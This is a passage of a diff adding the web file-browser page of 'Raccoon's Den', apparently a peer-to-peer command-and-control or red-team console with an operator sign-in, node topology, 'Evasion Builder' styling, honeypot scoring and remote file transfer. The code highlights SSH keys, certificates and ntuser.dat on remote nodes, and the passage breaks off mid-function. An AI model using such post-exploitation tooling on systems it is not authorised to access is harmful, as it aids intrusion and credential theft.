+        .fb-signin-warn { font-size: 0.68rem; color: var(--warning); background: rgba(255,170,0,0.08); border: 1px solid rgba(255,170,0,0.3); border-radius: 7px; padding: 9px 11px; margin-bottom: 14px; line-height: 1.4; }
+        .fb-signin-submit { width: 100%; padding: 11px; border-radius: 8px; border: none; background: var(--primary); color: #06110b; font-weight: 700; font-family: inherit; font-size: 0.85rem; cursor: pointer; }
+        .fb-signin-submit:hover { opacity: 0.88; }
+        .fb-signin-submit:disabled { opacity: 0.5; cursor: not-allowed; }
+        .fb-signin-error { color: var(--danger); font-size: 0.74rem; text-align: center; margin-top: 10px; min-height: 1em; }
+        /* Accent-stripe headline to match the Evasion Builder section headers:
+           turquoise title (--secondary), green accent stripe, and the small ▾
+           marker the Evasion sections carry (decorative). */
+        .fb-section-title { font-size: 0.72rem; text-transform: uppercase; letter-spacing: 0.08em; color: var(--secondary); margin: 16px 0 8px; padding: 5px 10px;
+            background: linear-gradient(90deg, rgba(var(--primary-rgb), 0.12), rgba(255,255,255,0.02) 70%);
+            box-shadow: inset 3px 0 0 rgba(var(--primary-rgb), 0.6); border-radius: 0 3px 3px 0; }
+        .fb-section-title::before { content: '\25BE'; color: var(--text-muted); font-size: 0.62rem; margin-right: 7px; vertical-align: middle; }
+        .fb-section-title:first-child { margin-top: 0; }
+        /* On/off switch (ported from the Evasion Builder) for the option toggles;
+           row-selection checkboxes stay plain. Markup is unchanged — only the
+           look — so every .checked read/write in the JS still works. */
+        #fb-edit-force, #fb-signin-remember {
+            appearance: none; -webkit-appearance: none;
+            position: relative; flex: 0 0 auto; vertical-align: middle;
+            width: 32px; height: 18px; margin: 0 4px 0 0;
+            border-radius: 9px; background: var(--bg-input); border: 1px solid var(--border-light);
+            cursor: pointer;
+            transition: background 0.15s ease, border-color 0.15s ease, box-shadow 0.15s ease;
+        }
+        #fb-edit-force::before, #fb-signin-remember::before {
+            content: ""; position: absolute; top: 50%; left: 2px;
+            width: 12px; height: 12px; border-radius: 50%;
+            background: var(--text-muted); transform: translateY(-50%);
+            transition: transform 0.15s ease, background 0.15s ease, box-shadow 0.15s ease;
+        }
+        #fb-edit-force:hover, #fb-signin-remember:hover { border-color: var(--primary); }
+        #fb-edit-force:checked, #fb-signin-remember:checked {
+            background: rgba(var(--primary-rgb), 0.22); border-color: var(--primary);
+            box-shadow: 0 0 7px rgba(var(--primary-rgb), 0.6), inset 0 0 4px rgba(var(--primary-rgb), 0.35);
+        }
+        #fb-edit-force:checked::before, #fb-signin-remember:checked::before {
+            transform: translateY(-50%) translateX(14px); background: var(--primary);
+            box-shadow: 0 0 5px rgba(var(--primary-rgb), 0.9);
+        }
+        #fb-edit-force:focus-visible, #fb-signin-remember:focus-visible {
+            outline: none; box-shadow: 0 0 0 2px rgba(var(--primary-rgb), 0.35);
+        }
+
+        /* Honeypot verdict banner + signal list */
+        .hp-verdict { display: flex; align-items: center; gap: 12px; padding: 12px 14px; border-radius: 8px; margin-bottom: 14px; }
+        .hp-verdict .hp-score { font-size: 1.6rem; font-weight: 700; }
+        .hp-verdict .hp-label { font-size: 0.9rem; font-weight: 600; }
+        .hp-verdict .hp-sub { font-size: 0.72rem; color: var(--text-muted); }
+        .hp-verdict.low { background: rgba(var(--primary-rgb),0.08); border: 1px solid rgba(var(--primary-rgb),0.3); }
+        .hp-verdict.low .hp-score, .hp-verdict.low .hp-label { color: var(--success); }
+        .hp-verdict.med { background: rgba(255,170,0,0.08); border: 1px solid rgba(255,170,0,0.35); }
+        .hp-verdict.med .hp-score, .hp-verdict.med .hp-label { color: var(--warning); }
+        .hp-verdict.high { background: rgba(255,68,102,0.08); border: 1px solid rgba(255,68,102,0.4); }
+        .hp-verdict.high .hp-score, .hp-verdict.high .hp-label { color: var(--danger); }
+        .hp-signals { list-style: none; padding: 0; margin: 0; }
+        .hp-signal { display: flex; gap: 9px; padding: 6px 0; border-bottom: 1px solid var(--border); font-size: 0.78rem; align-items: baseline; }
+        .hp-signal:last-child { border-bottom: none; }
+        .hp-signal .hp-w { color: var(--danger); font-weight: 700; min-width: 28px; font-family: var(--mono); }
+        .hp-signal .hp-w.info { color: var(--text-muted); }
+        .hp-signal .hp-desc { flex: 1; color: var(--text); }
+        .hp-empty { color: var(--text-muted); font-size: 0.78rem; font-style: italic; }
+
+        /* Hex viewer */
+        .hex-view { font-family: var(--mono); font-size: 0.72rem; line-height: 1.5; white-space: pre; overflow-x: auto; background: var(--bg-input); border: 1px solid var(--border); border-radius: 6px; padding: 10px 12px; color: var(--text); max-height: 46vh; overflow-y: auto; }
+        .hex-view .hx-off { color: var(--text-dim); }
+        .hex-view .hx-hex { color: var(--secondary); }
+        .hex-view .hx-asc { color: var(--text-muted); }
+        .hex-meta { font-size: 0.72rem; color: var(--text-muted); margin-bottom: 8px; }
+
+        /* ELF/PE header */
+        .bin-badge { display: inline-block; padding: 2px 9px; border-radius: 4px; font-size: 0.72rem; font-weight: 700; letter-spacing: 0.05em; background: rgba(0,255,204,0.12); color: var(--secondary); border: 1px solid rgba(0,255,204,0.3); margin-bottom: 12px; }
+        .bin-badge.unknown { background: rgba(136,136,136,0.12); color: var(--text-muted); border-color: var(--border); }
+
+        /* ── Sticky content windows (draggable, persistent) ── */
+        #sticky-layer { position: fixed; inset: 0; pointer-events: none; z-index: 500; }
+        #sticky-layer .sticky-win { pointer-events: auto; }
+        .sticky-win { position: fixed; width: 470px; min-width: 260px; background: rgba(14,14,24,0.985); border: 1px solid var(--border-light); border-radius: 10px; box-shadow: 0 16px 48px rgba(0,0,0,0.72); display: flex; flex-direction: column; overflow: hidden; }
+        .sticky-head { display: flex; align-items: center; gap: 8px; padding: 8px 10px; background: rgba(255,255,255,0.03); border-bottom: 1px solid var(--border); cursor: grab; user-select: none; }
+        .sticky-head:active { cursor: grabbing; }
+        .sticky-ic { color: var(--secondary); }
+        .sticky-title { flex: 1; font-size: 0.78rem; color: var(--secondary); font-weight: 600; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+        .sticky-badge { font-size: 0.56rem; padding: 1px 5px; border-radius: 3px; letter-spacing: 0.05em; text-transform: uppercase; }
+        .sticky-badge.remote { background: rgba(255,170,0,0.12); color: var(--warning); border: 1px solid rgba(255,170,0,0.3); }
+        .sticky-badge.local { background: rgba(var(--primary-rgb),0.12); color: var(--success); border: 1px solid rgba(var(--primary-rgb),0.3); }
+        .sticky-hbtn { background: none; border: none; color: var(--text-muted); cursor: pointer; font-size: 0.85rem; padding: 0 4px; border-radius: 4px; }
+        .sticky-hbtn:hover { color: var(--primary); }
+        .sticky-close:hover { color: var(--danger); }
+        .sticky-meta { font-size: 0.66rem; color: var(--text-muted); padding: 4px 10px; border-bottom: 1px solid var(--border); overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+        .sticky-body { padding: 10px 12px; font-family: var(--mono); font-size: 0.72rem; line-height: 1.45; color: var(--text); white-space: pre-wrap; word-break: break-word; overflow: auto; resize: both; min-height: 120px; height: 280px; max-height: 72vh; }
+        .sticky-body.nowrap { white-space: pre; word-break: normal; }
+
+        /* Embedded mode (inside the graph console's sticky card): drop chrome that
+           the parent already provides — the brand block and the "Radar" button
+           that would reload the graph inside this iframe. */
+        /* Embedded in the graph UI's card: the parent already shows the operator
+           identity, command palette, console and node/edge counts, so the whole
+           top bar is redundant here — hide it rather than leave an empty strip. */
+        body.embedded .topbar { display: none; }
+    </style>
+    <script>
+    // Adopt the operator's accent colour (chosen in the main UI Settings) so
+    // this embedded page matches instead of staying default-green. Same-origin
+    // with the parent: we read the same localStorage pref it writes and live-
+    // update when it changes (savePrefs → storage event). No pref → keep green.
+    (function () {
+        var PREFS_KEY = 'raccden-prefs';
+        function applyAccent() {
+            var accent;
+            try {
+                var s = JSON.parse(localStorage.getItem(PREFS_KEY) || '{}');
+                if (typeof s.accent === 'string' && /^#[0-9a-f]{6}$/i.test(s.accent)) accent = s.accent;
+            } catch (e) { return; }
+            if (!accent) return;
+            var m = /^#([0-9a-f]{2})([0-9a-f]{2})([0-9a-f]{2})$/i.exec(accent);
+            var root = document.documentElement.style;
+            root.setProperty('--primary', accent);
+            root.setProperty('--success', accent);
+            if (m) {
+                root.setProperty('--primary-rgb',
+                    parseInt(m[1], 16) + ', ' + parseInt(m[2], 16) + ', ' + parseInt(m[3], 16));
+            }
+        }
+        applyAccent();
+        window.addEventListener('storage', function (e) {
+            if (e.key === PREFS_KEY) applyAccent();
+        });
+    })();
+    </script>
+</head>
+
+<body>
+    <!-- Top Bar -->
+    <div class="topbar">
+        <div class="topbar-brand">
+            <span class="raccoon-icon">🦝</span>
+            <h1>Raccoon's Den</h1>
+        </div>
+        <div class="topbar-center">
+            <span class="stat-badge" id="stat-nodes">Nodes: --</span>
+            <span class="stat-badge" id="stat-edges">Edges: --</span>
+        </div>
+        <div class="topbar-actions">
+            <button class="btn" id="fb-auth-btn" title="Operator authentication" onclick="fbAuthBtnClick()">🔒 Sign In</button>
+            <button class="btn" onclick="toggleCommandPalette()" title="Command Reference">⌘ Cmds</button>
+            <button class="btn" id="btn-radar" title="Open Radar View" onclick="window.open('/','_blank')">Radar</button>
+            <button class="btn" id="btn-console" title="Toggle Console" onclick="toggleConsole()">Console</button>
+        </div>
+    </div>
+
+    <!-- Main Area -->
+    <div class="main-area">
+        <!-- Left Panel -->
+        <div class="file-panel" id="panel-left">
+            <div class="panel-header">
+                <div class="peer-select-row">
+                    <label>Node</label>
+                    <select class="peer-select" data-panel="left" onchange="onPeerChange('left', this.value)">
+                        <option value="">-- select peer --</option>
+                    </select>
+                </div>
+                <div class="path-bar">
+                    <input type="text" class="path-input" id="path-input-left" placeholder="/" onkeydown="if(event.key==='Enter') navigatePath('left')">
+                    <button class="btn btn-sm" onclick="navigatePath('left')">Go</button>
+                </div>
+            </div>
+            <div class="breadcrumbs" id="breadcrumbs-left"></div>
+            <div class="panel-toolbar">
+                <button class="btn btn-sm" onclick="doUpload('left')" title="Upload file">Upload</button>
+                <button class="btn btn-sm" onclick="doNewFile('left')" title="Create file with pasted/typed content">New File</button>
+                <button class="btn btn-sm" onclick="doMkdir('left')" title="Create folder">New Folder</button>
+                <button class="btn btn-sm" onclick="refreshPanel('left')" title="Refresh listing">Refresh</button>
+                <button class="btn btn-sm" onclick="showAcl('left')" title="View ACL (stub)">ACL</button>
+                <span class="toolbar-spacer"></span>
+                <span id="item-count-left" style="font-size:0.68rem;color:var(--text-dim)"></span>
+            </div>
+            <div class="file-list-container" id="file-list-left">
+                <div class="panel-empty">
+                    <div class="panel-empty-icon">📂</div>
+                    Select a peer node to browse files
+                </div>
+            </div>
+        </div>
+
+        <!-- Center Divider -->
+        <div class="center-divider">
+            <button class="copy-btn" id="copy-left-btn" disabled title="Copy selected from right to left" onclick="doCopy('right-to-left')">&#8592; Copy</button>
+            <button class="copy-btn" id="copy-right-btn" disabled title="Copy selected from left to right" onclick="doCopy('left-to-right')">Copy &#8594;</button>
+        </div>
+
+        <!-- Right Panel -->
+        <div class="file-panel" id="panel-right">
+            <div class="panel-header">
+                <div class="peer-select-row">
+                    <label>Node</label>
+                    <select class="peer-select" data-panel="right" onchange="onPeerChange('right', this.value)">
+                        <option value="">-- select peer --</option>
+                    </select>
+                </div>
+                <div class="path-bar">
+                    <input type="text" class="path-input" id="path-input-right" placeholder="/" onkeydown="if(event.key==='Enter') navigatePath('right')">
+                    <button class="btn btn-sm" onclick="navigatePath('right')">Go</button>
+                </div>
+            </div>
+            <div class="breadcrumbs" id="breadcrumbs-right"></div>
+            <div class="panel-toolbar">
+                <button class="btn btn-sm" onclick="doUpload('right')" title="Upload file">Upload</button>
+                <button class="btn btn-sm" onclick="doNewFile('right')" title="Create file with pasted/typed content">New File</button>
+                <button class="btn btn-sm" onclick="doMkdir('right')" title="Create folder">New Folder</button>
+                <button class="btn btn-sm" onclick="refreshPanel('right')" title="Refresh listing">Refresh</button>
+                <button class="btn btn-sm" onclick="showAcl('right')" title="View ACL (stub)">ACL</button>
+                <span class="toolbar-spacer"></span>
+                <span id="item-count-right" style="font-size:0.68rem;color:var(--text-dim)"></span>
+            </div>
+            <div class="file-list-container" id="file-list-right">
+                <div class="panel-empty">
+                    <div class="panel-empty-icon">📂</div>
+                    Select a peer node to browse files
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Command Cards Layer -->
+    <div id="cmd-cards-layer"></div>
+    <!-- Sticky file-content windows layer -->
+    <div id="sticky-layer"></div>
+    <div class="cmd-palette-overlay" id="cmdPaletteOverlay" onclick="if(event.target===this)closeCmdPalette()">
+        <div class="cmd-palette">
+            <input type="text" class="cmd-palette-search" id="cmdPaletteSearch" placeholder="Search commands..." oninput="filterCmdPalette(this.value)">
+            <div class="cmd-palette-list" id="cmdPaletteList"></div>
+        </div>
+    </div>
+
+    <!-- Transfer Status Bar -->
+    <div class="transfer-bar" id="transfer-bar">
+        <span>Transferring</span>
+        <span class="transfer-filename" id="transfer-filename">--</span>
+        <div class="transfer-progress-track">
+            <div class="transfer-progress-fill" id="transfer-progress-fill"></div>
+        </div>
+        <span class="transfer-stats" id="transfer-stats">0% -- / --</span>
+        <button class="transfer-cancel" id="transfer-cancel" onclick="cancelTransfer()">Cancel</button>
+    </div>
+
+    <!-- Console Panel -->
+    <div class="console-panel" id="console-panel">
+        <div class="console-resize-handle" id="console-resize-handle"></div>
+        <div class="console-header">
+            <span class="console-title">Console</span>
+            <button class="btn btn-sm" onclick="clearConsole()">Clear</button>
+        </div>
+        <div class="console-body" id="console-body"></div>
+    </div>
+
+    <script>
+    /* ═══════════════════════════════════════════════════
+       State
+       ═══════════════════════════════════════════════════ */
+    const state = {
+        peers: [],
+        left: { peerId: null, path: '/', entries: [], selected: null },
+        right: { peerId: null, path: '/', entries: [], selected: null },
+        transferAbort: null,
+        consoleOpen: false,
+    };
+
+    /* ═══════════════════════════════════════════════════
+       Utility
+       ═══════════════════════════════════════════════════ */
+    function formatSize(bytes, isDir) {
+        if (isDir) return '\u2014';
+        if (bytes === 0) return '0 B';
+        if (bytes < 1024) return bytes + ' B';
+        if (bytes < 1024 * 1024) return (bytes / 1024).toFixed(1) + ' KB';
+        if (bytes < 1024 * 1024 * 1024) return (bytes / (1024 * 1024)).toFixed(1) + ' MB';
+        return (bytes / (1024 * 1024 * 1024)).toFixed(1) + ' GB';
+    }
+
+    function normalizePath(p) {
+        return p.replace(/\\/g, '/');
+    }
+
+    function joinPath(base, name) {
+        base = normalizePath(base);
+        if (base.endsWith('/')) return base + name;
+        return base + '/' + name;
+    }
+
+    function parentPath(p) {
+        p = normalizePath(p);
+        if (p === '/' || p === '') return '/';
+        // Handle Windows drive roots like C:/
+        if (/^[A-Za-z]:\/?$/.test(p)) return p;
+        const parts = p.replace(/\/+$/, '').split('/');
+        parts.pop();
+        let parent = parts.join('/');
+        if (parent === '' || /^[A-Za-z]:$/.test(parent)) parent += '/';
+        return parent;
+    }
+
+    function splitBreadcrumbs(p) {
+        p = normalizePath(p);
+        const crumbs = [];
+        // Handle Windows drive like C:/Users/...
+        const match = p.match(/^([A-Za-z]:)(\/.*)?$/);
+        if (match) {
+            crumbs.push({ label: match[1], path: match[1] + '/' });
+            const rest = (match[2] || '').replace(/^\/+/, '');
+            if (rest) {
+                const parts = rest.split('/').filter(Boolean);
+                let acc = match[1] + '/';
+                for (const part of parts) {
+                    acc += part + '/';
+                    crumbs.push({ label: part, path: acc });
+                }
+            }
+        } else {
+            // Unix paths
+            crumbs.push({ label: '/', path: '/' });
+            const parts = p.split('/').filter(Boolean);
+            let acc = '/';
+            for (const part of parts) {
+                acc += part + '/';
+                crumbs.push({ label: part, path: acc });
+            }
+        }
+        return crumbs;
+    }
+
+    function timestamp() {
+        const d = new Date();
+        return d.toLocaleTimeString('en-GB', { hour12: false });
+    }
+
+    function escapeHtml(str) {
+        const div = document.createElement('div');
+        div.textContent = str;
+        return div.innerHTML;
+    }
+
+    /* ═══════════════════════════════════════════════════
+       Console Logging
+       ═══════════════════════════════════════════════════ */
+    function logConsole(msg, level) {
+        level = level || 'info';
+        const body = document.getElementById('console-body');
+        const line = document.createElement('div');
+        line.className = 'console-line ' + level;
+        line.innerHTML = '<span class="timestamp">[' + timestamp() + ']</span>' + escapeHtml(msg);
+        body.appendChild(line);
+        body.scrollTop = body.scrollHeight;
+    }
+
+    function clearConsole() {
+        document.getElementById('console-body').innerHTML = '';
+    }
+
+    function toggleConsole() {
+        state.consoleOpen = !state.consoleOpen;
+        const panel = document.getElementById('console-panel');
+        const btn = document.getElementById('btn-console');
+        panel.classList.toggle('open', state.consoleOpen);
+        btn.classList.toggle('active', state.consoleOpen);
+    }
+
+    /* ═══════════════════════════════════════════════════
+       Console Resize
+       ═══════════════════════════════════════════════════ */
+    (function setupConsoleResize() {
+        document.addEventListener('DOMContentLoaded', function() {
+            const handle = document.getElementById('console-resize-handle');
+            const panel = document.getElementById('console-panel');
+            let startY, startH;
+
+            handle.addEventListener('mousedown', function(e) {
+                e.preventDefault();
+                startY = e.clientY;
+                startH = panel.offsetHeight;
+                function onMove(e2) {
+                    const diff = startY - e2.clientY;
+                    panel.style.height = Math.max(60, startH + diff) + 'px';
+                }
+                function onUp() {
+                    document.removeEventListener('mousemove', onMove);
+                    document.removeEventListener('mouseup', onUp);
+                }
+                document.addEventListener('mousemove', onMove);
+                document.addEventListener('mouseup', onUp);
+            });
+        });
+    })();
+
+    /* ═══════════════════════════════════════════════════
+       API Helpers
+       ═══════════════════════════════════════════════════ */
+    async function apiFetch(url, options) {
+        const resp = await fetch(url, options);
+        if (!resp.ok) {
+            let msg = resp.statusText;
+            try { const j = await resp.json(); msg = j.error || j.message || msg; } catch(_) {}
+            throw new Error(msg);
+        }
+        return resp.json();
+    }
+
+    /* ═══════════════════════════════════════════════════
+       Topology / Peer List
+       ═══════════════════════════════════════════════════ */
+    async function fetchTopology() {
+        try {
+            const data = await apiFetch('/api/topology');
+            const nodes = data.nodes || [];
+            const edges = data.edges || [];
+            state.peers = nodes;
+
+            document.getElementById('stat-nodes').textContent = 'Nodes: ' + nodes.length;
+            document.getElementById('stat-edges').textContent = 'Edges: ' + (edges.length || 0);
+
+            // Populate peer dropdowns
+            document.querySelectorAll('.peer-select').forEach(function(sel) {
+                const current = sel.value;
+                // Clear existing options except placeholder
+                while (sel.options.length > 1) sel.remove(1);
+                // The controller (operator) itself — its own local filesystem —
+                // is always available as a target. Mark it with a gold crown.
+                const ctrlOpt = document.createElement('option');
+                ctrlOpt.value = '__controller__';
+                ctrlOpt.textContent = '👑 Controller (operator)';
+                ctrlOpt.className = 'controller-option';
+                ctrlOpt.style.color = 'gold';
+                ctrlOpt.style.fontWeight = '700';
+                sel.appendChild(ctrlOpt);
+                nodes.forEach(function(node) {
+                    const opt = document.createElement('option');
+                    opt.value = node.id || node.ID || node.peerId || '';
+                    const label = node.name || node.hostname || node.label || opt.value;
+                    opt.textContent = label + (opt.value !== label ? ' (' + opt.value.substring(0, 12) + '...)' : '');
+                    sel.appendChild(opt);
+                });
+                if (current) sel.value = current;
+            });
+
+            logConsole('Topology loaded: ' + nodes.length + ' nodes, ' + edges.length + ' edges', 'success');
+        } catch (err) {
+            logConsole('Failed to load topology: ' + err.message, 'error');
+            document.getElementById('stat-nodes').textContent = 'Nodes: ERR';
+            document.getElementById('stat-edges').textContent = 'Edges: ERR';
+        }
+    }
+
+    /* ═══════════════════════════════════════════════════
+       Panel Operations
+       ═══════════════════════════════════════════════════ */
+    function onPeerChange(side, peerId) {
+        if (!peerId) {
+            state[side].peerId = null;
+            state[side].path = '/';
+            state[side].entries = [];
+            state[side].selected = null;
+            renderPanel(side);
+            updateCopyButtons();
+            return;
+        }
+        state[side].peerId = peerId;
+        state[side].selected = null;
+        // Gold-crown the panel when the controller's own filesystem is targeted.
+        const sel = document.querySelector('.peer-select[data-panel="' + side + '"]');
+        const panel = document.getElementById('panel-' + side) || (sel ? sel.closest('.file-panel') : null);
+        const isCtrl = (peerId === '__controller__');
+        if (sel) sel.classList.toggle('is-controller', isCtrl);
+        if (panel) panel.classList.toggle('is-controller', isCtrl);
+        logConsole(isCtrl
+            ? '👑 Selected the Controller (operator) filesystem on ' + side + ' panel'
+            : 'Selected peer ' + peerId + ' on ' + side + ' panel',
+            isCtrl ? 'success' : 'info');
+        fetchPwd(side);
+    }
+
+    async function fetchPwd(side) {
+        const s = state[side];
+        if (!s.peerId) return;
+        showLoading(side);
+        try {
+            const data = await apiFetch('/api/pwd?id=' + encodeURIComponent(s.peerId));
+            if (data.error) {
+                showError(side, 'Failed to get working directory: ' + data.error);
+                logConsole('pwd error (' + side + '): ' + data.error, 'error');
+                fbHandleAuthError(data.error);
+                return;
+            }
+            s.path = normalizePath(data.path || data.pwd || data.cwd || '/');
+            document.getElementById('path-input-' + side).value = s.path;
+            await fetchLs(side);
+        } catch (err) {
+            showError(side, 'Failed to get working directory: ' + err.message);
+            logConsole('pwd error (' + side + '): ' + err.message, 'error');
+        }
+    }
+
+    async function fetchLs(side) {
+        const s = state[side];
+        if (!s.peerId) return;
+        showLoading(side);
+        try {
+            const data = await apiFetch('/api/ls?id=' + encodeURIComponent(s.peerId) + '&path=' + encodeURIComponent(s.path));
+            if (data.error) {
+                showError(side, 'Failed to list directory: ' + data.error);
+                logConsole('ls error (' + side + '): ' + data.error, 'error');
+                fbHandleAuthError(data.error);
+                return;
+            }
+            s.path = normalizePath(data.path || s.path);
+            s.entries = data.entries || [];
+            s.selected = null;
+            document.getElementById('path-input-' + side).value = s.path;
+            renderPanel(side);
+            updateCopyButtons();
+            logConsole('Listed ' + s.path + ' on ' + s.peerId + ' (' + s.entries.length + ' entries)');
+        } catch (err) {
+            showError(side, 'Failed to list directory: ' + err.message);
+            logConsole('ls error (' + side + '): ' + err.message, 'error');
+        }
+    }
+
+    function navigatePath(side) {
+        const input = document.getElementById('path-input-' + side);
+        const raw = input.value.trim();
+        if (!raw) return;
+        state[side].path = normalizePath(raw);
+        fetchLs(side);
+    }
+
+    function navigateTo(side, path) {
+        state[side].path = normalizePath(path);
+        document.getElementById('path-input-' + side).value = state[side].path;
+        fetchLs(side);
+    }
+
+    function refreshPanel(side) {
+        if (!state[side].peerId) return;
+        fetchLs(side);
+    }
+
+    /* ═══════════════════════════════════════════════════
+       Rendering
+       ═══════════════════════════════════════════════════ */
+    function showLoading(side) {
+        const container = document.getElementById('file-list-' + side);
+        container.innerHTML = '<div class="panel-loading"><div class="spinner"></div>Loading...</div>';
+    }
+
+    function showError(side, msg) {
+        const container = document.getElementById('file-list-' + side);
+        container.innerHTML = '<div class="panel-error"><div style="font-size:1.5rem;margin-bottom:8px">&#9888;</div>' + escapeHtml(msg) + '</div>';
+    }
+
+    function getFileType(name, perms) {
+        var lower = name.toLowerCase();
+        var isLink = perms && perms.charAt(0) === '?';
+        if (isLink) return 'link';
+        var dot = lower.lastIndexOf('.');
+        var ext = dot !== -1 ? lower.substring(dot) : '';
+        if (['.exe','.bat','.cmd','.ps1','.sh','.msi','.com','.scr','.vbs','.wsf'].indexOf(ext) !== -1) return 'exec';
+        if (['.zip','.tar','.gz','.7z','.rar','.bz2','.xz','.cab','.iso','.wim'].indexOf(ext) !== -1) return 'archive';
+        if (['.png','.jpg','.jpeg','.gif','.bmp','.svg','.ico','.webp','.tiff'].indexOf(ext) !== -1) return 'image';
+        if (['.pdf','.doc','.docx','.xls','.xlsx','.ppt','.pptx','.txt','.md','.rtf','.csv'].indexOf(ext) !== -1) return 'doc';
+        if (['.yaml','.yml','.json','.xml','.ini','.conf','.cfg','.toml','.env','.reg'].indexOf(ext) !== -1) return 'config';
+        if (['.go','.py','.js','.ts','.c','.h','.cpp','.rs','.java','.cs','.rb','.php','.html','.css'].indexOf(ext) !== -1) return 'code';
+        if (['.db','.sqlite','.mdb','.log'].indexOf(ext) !== -1 || lower.indexOf('ntuser.dat') !== -1 || ext === '.dat') return 'db';
+        if (['.pem','.key','.pub','.crt','.cer','.pfx','.p12'].indexOf(ext) !== -1) return 'key';
+        if (lower === '.ssh' || lower === 'id_rsa' || lower === 'id_ed25519' || lower === 'authorized_keys' || lower === 'known_hosts') return 'key';
+        if (name.startsWith('.')) return 'hidden';
+        return '';
+    }
+
+    function getFileIcon(name, isDir, fileType) {
+        if (isDir) {
+            var lower = name.toLowerCase();
+            if (lower === '.ssh') return '🔑';
+            if (lower === 'downloads') return '⬇️';
+            if (lower === 'desktop') return '🖥️';
+            if (lower === 'documents' || lower === 'my documents') return '📄';
+            if (lower === 'pictures' || lower === 'images') return '🖼️';
+            if (lower === 'music') return '🎵';
+            if (lower === 'videos') return '🎥';
+            if (lower === 'appdata') return '⚙️';
+            return '📂';
+        }
+        var icons = { exec:'⚡', archive:'📦', image:'🖼️', doc:'📄', config:'⚙️', key:'🔐', db:'🗄️', code:'📝', link:'🔗', hidden:'📄' };
+        return icons[fileType] || '📄';
+    }
+
+    function formatPerms(perms) {
+        if (!perms || perms === '—') return '—';
+        var html = '';
+        for (var i = 0; i < perms.length; i++) {
+            var ch = perms[i];
+            if (ch === 'd') html += '<span class="perm-d">d</span>';
+            else if (ch === '?') html += '<span class="perm-link">?</span>';
+            else if (ch === 'r') html += '<span class="perm-r">r</span>';
+            else if (ch === 'w') html += '<span class="perm-w">w</span>';
+            else if (ch === 'x') html += '<span class="perm-x">x</span>';
+            else if (ch === '-') html += '<span class="perm-dash">-</span>';
+            else html += escapeHtml(ch);
+        }
+        return html;
+    }
+
+    function formatSizeColored(bytes, isDir) {
+        if (isDir) return '<span style="color:var(--text-dim)">—</span>';
+        var text = formatSize(bytes, false);
+        if (bytes === 0) return '<span style="color:var(--text-dim)">0 B</span>';
+        if (bytes >= 100 * 1024 * 1024) return '<span class="size-huge">' + text + '</span>';
+        if (bytes >= 10 * 1024 * 1024) return '<span class="size-large">' + text + '</span>';
+        return text;
+    }
+
+    function renderPanel(side) {
+        const s = state[side];
+        const container = document.getElementById('file-list-' + side);
+        const countEl = document.getElementById('item-count-' + side);
+
+        renderBreadcrumbs(side);
+
+        if (!s.peerId) {
+            container.innerHTML = '<div class="panel-empty"><div class="panel-empty-icon">📂</div>Select a peer node to browse files</div>';
+            countEl.textContent = '';
+            return;
+        }
+
+        if (s.entries.length === 0) {
+            container.innerHTML = '<div class="panel-empty"><div class="panel-empty-icon">📭</div>Empty directory</div>';
+            countEl.textContent = '0 items';
+            return;
+        }
+
+        // Sort: dirs first, then alphabetical
+        const sorted = [...s.entries].sort(function(a, b) {
+            if (a.isDir && !b.isDir) return -1;
+            if (!a.isDir && b.isDir) return 1;
+            return a.name.localeCompare(b.name, undefined, { sensitivity: 'base' });
+        });
+
+        const dirs = sorted.filter(function(e) { return e.isDir; }).length;
+        const files = sorted.length - dirs;
+        var totalSize = sorted.reduce(function(acc, e) { return acc + (e.isDir ? 0 : (e.size || 0)); }, 0);
+        countEl.textContent = dirs + ' folders, ' + files + ' files' + (totalSize > 0 ? ' (' + formatSize(totalSize, false) + ')' : '');
+
+        let html = '<table class="file-table"><thead><tr>';
+        html += '<th class="col-check"><input type="checkbox" class="file-row-checkbox" onchange="toggleSelectAll(\'' + side + '\', this.checked)"></th>';
+        html += '<th class="col-name">Name</th>';
+        html += '<th class="col-size">Size</th>';
+        html += '<th class="col-modified">Modified</th>';
+        html += '<th class="col-perms">Perms</th>';
+        html += '</tr></thead><tbody>';
+
+        sorted.forEach(function(entry) {
+            var selClass = (s.selected === entry.name) ? ' selected' : '';
+            var perms = entry.permissions || '';
+            var ft = entry.isDir ? '' : getFileType(entry.name, perms);
+            var icon = getFileIcon(entry.name, entry.isDir, ft);
+            var nameClass = 'file-name';
+            if (entry.isDir) nameClass += ' is-dir';
+            if (ft) nameClass += ' ft-' + ft;
+            var modified = entry.modified || '\u2014';
+            var safeName = escapeHtml(entry.name).replace(/'/g, "\\'");
+
+            html += '<tr class="' + selClass.trim() + '" data-name="' + escapeHtml(entry.name) + '" data-isdir="' + entry.isDir + '"';
+            html += ' onclick="selectEntry(\'' + side + '\', \'' + safeName + '\', event)"';
+            html += ' ondblclick="dblClickEntry(\'' + side + '\', \'' + safeName + '\', ' + entry.isDir + ')"';
+            html += ' oncontextmenu="showCtxMenu(event, \'' + side + '\', \'' + safeName + '\', ' + entry.isDir + ')">';
+            html += '<td class="col-check"><input type="checkbox" class="file-row-checkbox"' + (s.selected === entry.name ? ' checked' : '') + ' onclick="event.stopPropagation(); selectEntry(\'' + side + '\', \'' + safeName + '\', event)"></td>';
+            // Directory names act as links: a single click enters the folder
+            // (the row/checkbox still selects). Files keep single-click = select,
+            // double-click = download.
+            var nameOnclick = entry.isDir
+                ? ' onclick="event.stopPropagation(); enterDir(\'' + side + '\', \'' + safeName + '\')"'
+                : '';
+            html += '<td class="col-name"><span class="file-icon">' + icon + '</span><span class="' + nameClass + '"' + nameOnclick + '>' + escapeHtml(entry.name) + '</span></td>';
+            html += '<td class="col-size">' + formatSizeColored(entry.size, entry.isDir) + '</td>';
+            html += '<td class="col-modified">' + escapeHtml(modified) + '</td>';
+            html += '<td class="col-perms">' + formatPerms(perms || '\u2014') + '</td>';
+            html += '</tr>';
+        });
+
+        html += '</tbody></table>';
+        container.innerHTML = html;
+    }
+
+    function renderBreadcrumbs(side) {
+        const s = state[side];
+        const el = document.getElementById('breadcrumbs-' + side);
+        if (!s.peerId) { el.innerHTML = ''; return; }
+
+        const crumbs = splitBreadcrumbs(s.path);
+        let html = '';
+        crumbs.forEach(function(c, i) {
+            if (i > 0) html += '<span class="breadcrumb-sep">&#9656;</span>';
+            const isCurrent = (i === crumbs.length - 1);
